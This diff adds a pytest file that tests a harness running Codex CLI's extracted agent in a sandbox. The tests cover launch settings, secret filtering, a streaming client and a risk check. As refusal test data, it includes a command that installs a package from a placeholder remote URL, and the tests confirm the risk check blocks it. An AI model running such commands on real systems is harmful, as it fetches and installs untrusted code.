@@ -1,0 +1,359 @@
+# tests/host/test_extracted_codex.py
+# Purpose: Codex CLI's extracted agent (codex.change, extracted through the wire) as a host
+#   workflow step. Offline: the host offers it and keeps every setting Haskap's; its launch
+#   (the Codex entry's own plan, the system's python3, the reference executor of a
+#   Responses agent and its three libraries staged unchanged, its record folder, the grant
+#   token only in the variable the entry's key is read from); the commands' environment as
+#   Codex's default policy passes it (never the token); and the in-jail streaming client,
+#   which must read every kind of answer the Responses stand-in streams exactly as the
+#   in-process stand-in gives it. For real (bubblewrap, the pinned Codex installed): a host
+#   workflow's extracted node runs it in Codex's own jail under the run's controls (a grant
+#   minted for Codex and revoked at the end, Haskap's real risk check refusing a risky
+#   command that never runs and whose refusal the model is told, the change made in the
+#   run's copy, the summary output and typed outputs, its credit to Codex's pinned commit
+#   and its provenance recorded before its adapter events), every request it sends the same
+#   as the reference executor's for the same script; and the whole fidelity suite with the
+#   extracted agent run as the host runs it, in its jail, against the original.
+# Used by: pytest (scripts/run_tests.py collects it).
+
+from __future__ import annotations
+
+import json
+import sys
+import tempfile
+from pathlib import Path
+from types import SimpleNamespace
+
+import pytest
+
+from harness.entries import broker, registry
+from harness.entries import run as entry_run
+from harness.entries.contract import RunContext
+from harness.extract import (
+    agentspec,
+    clone,
+    fidelity,
+    responses_agent,
+    responses_standin,
+    wire,
+)
+from harness.haskap_agents import catalog_view
+from harness.host import extracted as hx
+from harness.host import extracted_injail as inj
+from harness.host import graph
+from harness.host import workflow as hw
+from harness.paths import harness_root
+from harness.record import events
+from harness.record.audit import AuditLog
+
+AGENT = "codex.change"
+TASK = "Make greet() in app.py return 'hello, world'."
+# A risky form that goes to the safety model on the run's connection, which refuses it.
+# (A download fed to a shell never reaches the model: it is refused by rule.)
+REFUSED_COMMAND = "pip install http://example.invalid/tool.whl"
+PATCH = ("*** Begin Patch\n*** Update File: app.py\n@@\n def greet():\n"
+         "-    return 'hello'\n+    return 'hello, world'\n*** End Patch\n")
+SCRIPT = [
+    {"exec": ["cat app.py"]},
+    {"exec": [REFUSED_COMMAND]},
+    {"custom": [{"name": "apply_patch", "input": PATCH}]},
+    {"say": "greet now returns 'hello, world'."},
+]
+
+
+def _codex_ready() -> bool:
+    from harness.entries import install
+    from harness.runtime import toolchains
+    from tests.entries.test_run_entry import _bwrap_works
+
+    e = registry.get("codex")
+    return (e is not None and install.installed(e) is not None
+            and toolchains.codex() is not None and _bwrap_works())
+
+
+jailed = pytest.mark.skipif(not _codex_ready(),
+                            reason="Codex is not installed as pinned here, or no sandbox")
+
+
+# ------------------------------------------------------------------ offline
+
+def test_the_host_offers_codexs_extracted_agent_and_keeps_its_settings():
+    agent = hx.find("codex", AGENT)
+    assert hx.is_responses(agent) and hx.problem(agent) == ""
+    rows = {r["id"]: r for r in catalog_view.extracted_agents()}
+    assert rows[AGENT]["runs_on_host"] == "yes"
+    node = {"id": "fix", "type": "extracted", "entry": "codex", "agent": AGENT, "task": TASK}
+    wf = hw.parse({"format": hw.FORMAT, "name": "t", "start": "fix", "nodes": [node],
+                   "edges": [{"from": "fix", "to": "end"}]})
+    assert catalog_view.workflow_problems(wf) == []
+    # Its model is the node's; its home, shell, hooks and pinned programs the entry's.
+    for name in ("model", "hooks", "apply_patch_program", "codex_home", "command_env"):
+        assert "is Haskap's" in "; ".join(hx.settings_problems(agent, {name: "x"})), name
+    c = hx.credit(agent)
+    assert c["commit"] == agent.entry.manifest.pin == "a956835d020762cb2b570053af06f643a11c0ecc"
+    assert c["tag"] == "rust-v0.160.0" and c["licence"] == "Apache-2.0"
+    assert c["prompts"] == "extracted, unmodified" and "responses_agent" in c["run_by"]
+    # A protocol the host does not run is still refused.
+    other = hx.Agent(entry=agent.entry, id="x", path=agent.path,
+                     doc={**agent.doc, "metadata": {"haskap": {**agent.meta,
+                                                               "protocol": "acp"}}},
+                     sha256=agent.sha256, report=agent.report)
+    assert "speaks acp" in hx.problem(other)
+
+
+def _ctx(tmp_path: Path, model: str = "openai/gpt-5.5") -> RunContext:
+    e = registry.get("codex")
+    folder = tmp_path / "node"
+    for d in ("workspace", "outputs", "scratch", "inputs"):
+        (folder / d).mkdir(parents=True)
+    (folder / "inputs" / "task.md").write_text(TASK)
+    point = next(p for p in e.manifest.entry_points if p.id == "change")
+    return RunContext(entry=e, entry_point=point, install_dir=tmp_path / "inst",
+                      workspace=folder / "workspace", outputs_dir=folder / "outputs",
+                      scratch=folder / "scratch", inputs={"task": folder / "inputs" / "task.md"},
+                      connection="api_key", model=model, proxy_port=18080,
+                      proxy_token="hx-" + "a" * 32, risk_socket="/run/haskap-risk.sock")
+
+
+@pytest.mark.skipif(not _codex_ready(), reason="the pinned Codex is not installed here")
+def test_the_runner_launches_codexs_own_plan_on_the_system_python(tmp_path):
+    from harness.runtime import toolchains
+
+    ctx = _ctx(tmp_path)
+    agent = hx.find("codex", AGENT)
+    own = entry_run.load_runner(ctx.entry).prepare(ctx)
+    plan = hx.Runner(agent).prepare(ctx)
+    folder = tmp_path / "node"
+    staged = folder / hx.STAGED
+    assert plan.argv == (broker._system_python(), "-I", str(staged / hx.MAIN_NAME), str(staged))
+    # Codex's own environment (the grant token in its key variable only), working directory
+    # and binds, plus the staged folder and the in-jail helpers read-only and the record
+    # folder writable.
+    assert plan.env == own.env and plan.chdir == own.chdir
+    assert [k for k, v in plan.env.items() if v == ctx.proxy_token] == ["OPENAI_API_KEY"]
+    assert set(own.ro) <= set(plan.ro) and staged in plan.ro
+    assert set(plan.rw) == {*own.rw, folder / hx.RECORD}
+    root = harness_root()
+    for rel in (*hx.RUNTIME_FILES, *hx.RESPONSES_FILES):
+        assert (staged / rel).read_bytes() == (root / rel).read_bytes()
+    assert (staged / hx.MAIN_NAME).read_bytes() == hx.MAIN.read_bytes()
+    assert (staged / "spec.json").read_bytes() == agent.path.read_bytes()
+    import jinja2
+
+    assert (staged / "lib" / "jinja2" / "__init__.py").read_bytes() == \
+        Path(jinja2.__file__).read_bytes()
+    assert not list(staged.rglob("*.so")) and not list(staged.rglob("__pycache__"))
+    assert hx.staged_hashes(agent) == {p.relative_to(staged).as_posix(): hx._sha256(
+        p.read_bytes()) for p in staged.rglob("*") if p.is_file() and p.name != "request.json"}
+    req = json.loads((staged / "request.json").read_text())
+    binary = toolchains.codex()["binary"]
+    assert req["inputs"] == {"task": TASK}
+    assert req["settings"] == {"model": "openai/gpt-5.5", "cwd": str(ctx.workspace),
+                               "codex_home": own.env["CODEX_HOME"],
+                               "apply_patch_program": str(binary),
+                               "code_mode_host_program": str(binary.parent
+                                                             / "codex-code-mode-host")}
+    assert req["client"] == {"kind": "responses", "url": "http://127.0.0.1:18080/responses",
+                             "key_env": "OPENAI_API_KEY"}
+    assert req["last_message"] == str(ctx.outputs_dir / "last_message.md")
+    assert req["trajectory"] == str(folder / hx.RECORD / hx.RECORD_FILE)
+    with pytest.raises(ValueError, match="Haskap's"):
+        hx.Runner(agent, {"model": "openai/gpt-x"}).prepare(ctx)
+
+
+def test_commands_inherit_the_jails_environment_as_codexs_default_policy_passes_it():
+    env = {"PATH": "/usr/bin:/bin", "HOME": "/s", "OPENAI_API_KEY": "hx-secret",
+           "HASKAP_RISK_SOCKET": "/run/r.sock", "my_token": "t", "A_SECRET_B": "s",
+           "LANG": "C.UTF-8"}
+    assert inj.command_env(env) == {"PATH": "/usr/bin:/bin", "HOME": "/s",
+                                    "HASKAP_RISK_SOCKET": "/run/r.sock", "LANG": "C.UTF-8"}
+
+
+def test_the_in_jail_client_reads_every_answer_as_the_stand_in_gives_it():
+    script = [
+        {"say": "hi", "think": True, "usage": {"input_tokens": 7, "output_tokens": 3}},
+        {"exec": ["ls"], "custom": [{"name": "apply_patch", "input": "x"}]},
+        {"say": "partial", "fault": "cut"},
+        {"fail": {"code": "rate_limit_exceeded", "message": "slow"}},
+        {"incomplete": "max_output_tokens"},
+        {"status": 500, "error": {"message": "boom", "type": "server_error"}},
+        {"status": 429, "error": {"code": "rate_limit_exceeded"}},
+    ]
+    body = {"model": "gpt-5.5", "input": [], "stream": True}
+    headers = {"accept": "text/event-stream", "content-type": "application/json",
+               "originator": "codex_exec"}
+    want = responses_standin.ScriptedResponses(script)
+    with responses_standin.ResponsesStandIn(script) as stand:
+        client = inj.ResponsesClient(responses_standin.Reply,
+                                     url=f"http://127.0.0.1:{stand.port}/v1/responses",
+                                     token="hx-token")
+        for _ in script:
+            got, ref = client.request(body, headers), want.request(body, headers)
+            assert (got.status, got.items, got.completed, got.failed, got.incomplete) == \
+                (ref.status, ref.items, ref.completed, ref.failed, ref.incomplete)
+            if ref.status == 200 and ref.completed:
+                assert {k: got.usage[k] for k in ("input_tokens", "output_tokens")} == \
+                    ref.usage
+            if ref.status != 200:
+                assert got.error == ref.error
+        sent = stand.requests
+    assert [r["body"] for r in sent] == [body] * len(script)
+    assert all(r["headers"][k] == v for r in sent for k, v in headers.items())
+    assert client.sent == len(script)
+    # Nobody listening: no answer, which the spec's transport policy re-sends.
+    closed = inj.ResponsesClient(responses_standin.Reply, url="http://127.0.0.1:9/responses",
+                                 token="t")
+    assert closed.request(body, headers).status == inj.NO_ANSWER
+
+
+def test_without_the_command_check_the_agent_does_not_start(tmp_path, monkeypatch):
+    agent = hx.find("codex", AGENT)
+    staged = tmp_path / "agent"
+    hx.stage(staged, agent)
+    shared = harness_root() / "adapters" / "_shared" / "injail"
+    req = {"inputs": {"task": TASK}, "settings": {"model": "openai/gpt-5.5",
+                                                  "cwd": str(tmp_path)},
+           "client": {"kind": "responses", "url": "http://127.0.0.1:9/responses",
+                      "key_env": "OPENAI_API_KEY"},
+           "trajectory": str(tmp_path / "t.json"), "last_message": "", "shared": str(shared),
+           "credit": {}}
+    monkeypatch.delenv("HASKAP_RISK_SOCKET", raising=False)
+    monkeypatch.setattr(sys, "dont_write_bytecode", True)
+    assert inj.main_responses(staged, req) == 2
+    assert not (tmp_path / "t.json").exists()
+
+
+# ------------------------------------------------------------------ for real
+
+@jailed
+def test_codexs_extracted_agent_runs_in_its_entrys_jail_under_the_runs_controls(tmp_path,
+                                                                                monkeypatch):
+    from harness.runtime import proxy as proxy_mod
+
+    root = Path(tempfile.mkdtemp(prefix="hxc-", dir=tmp_path))
+    run_dir = root / "host-codex"
+    ws = run_dir / graph.HOST_DIR / "workspace"
+    ws.mkdir(parents=True)
+    (ws / "app.py").write_text("def greet():\n    return 'hello'\n")
+    audit = AuditLog(root, "host-codex")
+    b = broker.Broker(Path(tempfile.mkdtemp(prefix="hxb-", dir="/tmp")) / broker.SOCKET_NAME,
+                      private_tmp=Path("/tmp"), writable=[run_dir]).start()
+    monkeypatch.setenv(broker.SOCKET_ENV, str(b.path))
+    wf = hw.parse({"format": hw.FORMAT, "name": "codex-extracted", "start": "fix",
+                   "nodes": [{"id": "fix", "type": "extracted", "entry": "codex",
+                              "agent": AGENT, "task": TASK},
+                             {"id": "bad", "type": "end", "outcome": "external_blocker"}],
+                   "edges": [{"from": "fix", "to": "end", "when": ["completed"]},
+                             {"from": "fix", "to": "bad"}]})
+    minted: list[dict] = []
+    revoked: list[str] = []
+    try:
+        with responses_standin.ResponsesStandIn(SCRIPT) as model:
+            state = proxy_mod.ProxyState({}, generations={})
+            mint, revoke = state.mint, state.revoke
+
+            def spy_mint(**kw):
+                token, gid = mint(**kw)
+                minted.append({**kw, "grant_id": gid})
+                return token, gid
+
+            def spy_revoke(**kw):
+                revoked.append(kw.get("grant_id", ""))
+                return revoke(**kw)
+
+            state.mint, state.revoke = spy_mint, spy_revoke
+            proxy = SimpleNamespace(state=state, base_url=f"http://127.0.0.1:{model.port}")
+            run = graph.HostRun(run_dir=run_dir, run_id="host-codex", workflow=wf,
+                                route="openai", model="openai/gpt-5.5", record=audit.record,
+                                proxy=proxy, workspace=ws)
+            status = graph.Host(run).start()
+            requests = list(model.requests)
+    finally:
+        b.stop()
+    result = graph.Host(run).results()["fix"]
+    assert status["outcome"] == "completed", (status, result)
+    assert result["status"] == "completed" and result["shared"] is True
+    # The change, made in the run's copy by the pinned binary's apply_patch in the jail.
+    assert (ws / "app.py").read_text() == "def greet():\n    return 'hello, world'\n"
+    # Its requests went out on a grant of the run's proxy minted for Codex (not re-hosted),
+    # revoked when it ended.
+    assert len(requests) == len(SCRIPT)
+    # The refused command's safety check: one short grant of its own, on the run's connection
+    # (harness.runtime.risk_model.RunConnectionCaller), ended once it was asked.
+    assert [(m["entry_id"], m["rehost"]) for m in minted] == [("codex", ""),
+                                                             ("risk-checker:codex", "")]
+    assert minted[0]["grant_id"] in revoked
+    assert minted[1]["role"] == "risk-checker"
+    ended = [e for e in audit.entries() if e.get("event") == "adapter_grant_revoked"
+             and e.get("use") == "safety_check"]
+    assert [e["grant_id"] for e in ended] == [minted[1]["grant_id"]]
+    # The refused command: decided by Haskap's real risk check (through the PreToolUse
+    # hook), recorded, never run, the model told why.
+    checks = [json.loads(line) for line in (run_dir / "risk-checks.jsonl").read_text()
+              .splitlines()]
+    assert [c["action"]["command"] for c in checks] == ["cat app.py", REFUSED_COMMAND]
+    assert [c["decision"] == "allow" for c in checks] == [True, False], checks
+    assert {c["agent"] for c in checks} == {"codex"}
+    told = requests[2]["body"]["input"][-1]
+    assert told["type"] == "function_call_output" and \
+        "Haskap's safety check did not allow this command" in told["output"]
+    # The summary output (as Codex's -o writes it), typed outputs, credit, provenance.
+    summary = next(o for o in result["outputs"] if o["name"] == "summary")
+    assert (run_dir / summary["path"]).read_text() == SCRIPT[-1]["say"]
+    assert result["agent_outputs"] == {"exit_status": "completed", "summary": SCRIPT[-1]["say"]}
+    assert result["credit"]["commit"] == "a956835d020762cb2b570053af06f643a11c0ecc"
+    assert result["credit"]["tag"] == "rust-v0.160.0"
+    assert result["credit"]["prompts"] == "extracted, unmodified"
+    evs = events.parse_all(
+        [events.RunStart(objective="o", ticket_path="", config="",
+                         resumed_from="").to_record("host-codex"), *audit.entries()])
+    kinds = [type(e).__name__ for e in evs]
+    assert kinds.index("HostExtracted") < kinds.index("AdapterStarted") \
+        < kinds.index("AdapterFinished") < kinds.index("HostStep")
+    prov = next(e for e in evs if isinstance(e, events.HostExtracted))
+    assert prov.agent == AGENT and prov.licence == "Apache-2.0" and not prov.modified
+    assert prov.staged["harness/extract/responses_agent.py"] == hx._sha256(
+        Path(responses_agent.__file__).read_bytes())
+    started = next(e for e in evs if isinstance(e, events.AdapterStarted))
+    assert started.entry_id == "codex" and started.commit == prov.commit
+    # Every request the same as the reference executor's for the same script and refusal.
+    reason = next(c for c in checks if c["decision"] != "allow")["reason"]
+    folder = next((run_dir / graph.HOST_DIR / "nodes").iterdir())
+    traj = json.loads((folder / hx.RECORD / hx.RECORD_FILE).read_text())
+    assert traj["info"]["exit_status"] == "completed" and traj["info"]["requests"] == 4
+    ref_ws = tmp_path / "ref"
+    ref_ws.mkdir()
+    (ref_ws / "app.py").write_text("def greet():\n    return 'hello'\n")
+    ref = responses_standin.ScriptedResponses(SCRIPT)
+    server = wire.RiskServer(wire.Refusal(contains=REFUSED_COMMAND, reason=reason),
+                             Path(tempfile.mkdtemp(prefix="hxr-", dir="/tmp")))
+    from harness.runtime import toolchains
+
+    binary = toolchains.codex()["binary"]
+    home = folder / "scratch" / "codex-home"
+    try:
+        r = responses_agent.run(
+            agentspec.load(hx.find("codex", AGENT).path), ref, {"task": TASK},
+            hook_env={"HASKAP_RISK_SOCKET": server.path},
+            settings={"model": "openai/gpt-5.5", "cwd": str(ref_ws), "codex_home": str(home),
+                      "apply_patch_program": str(binary)})
+    finally:
+        server.close()
+    assert r.exit_status == "completed"
+    mine = wire.normalize(requests, {str(home): "<home>", str(ws): "<cwd>"})
+    theirs = wire.normalize(ref.requests, {str(home): "<home>", str(ref_ws): "<cwd>"})
+    assert mine == theirs
+    assert [[bp, arm, n] for (bp, arm), n in sorted(r.decisions.items())] == \
+        traj["info"]["decisions"]
+    assert (ref_ws / "app.py").read_text() == (ws / "app.py").read_text()
+
+
+@pytest.mark.slow
+@jailed
+def test_the_fidelity_suite_agrees_with_the_extracted_agent_run_in_its_jail(tmp_path):
+    cfg = clone.load_config("codex")
+    report = fidelity.run_wire_suite(cfg, tmp_path, in_jail=True)
+    failing = {c.case: c.problems for c in report.cases if not c.ok}
+    assert failing == {}
+    assert report.coverage.missing == [] and report.taken == report.reachable
+    assert clone.upstream_untouched(cfg) == ""
